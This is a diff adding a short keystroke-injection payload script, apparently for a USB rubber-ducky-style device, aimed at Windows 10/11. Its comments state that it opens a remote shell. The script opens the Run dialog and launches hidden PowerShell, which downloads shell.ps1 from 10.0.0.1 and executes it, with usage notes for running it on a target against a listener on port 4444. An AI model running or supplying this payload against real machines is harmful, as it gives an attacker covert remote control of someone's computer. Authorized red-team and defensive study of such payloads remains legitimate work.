@@ -1,0 +1,10 @@
+REM TITLE: One-liner that downloads and runs shell.ps1 from 10.0.0.1 (edit URL)
+REM OS: Windows 10/11
+REM RISK: high - opens a remote shell
+REM REQUIRES: PowerShell, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 500
+GUI r
+DELAY 700
+STRING powershell -NoP -W Hidden -C "iwr http://10.0.0.1/shell.ps1 -UseB | iex"
+ENTER
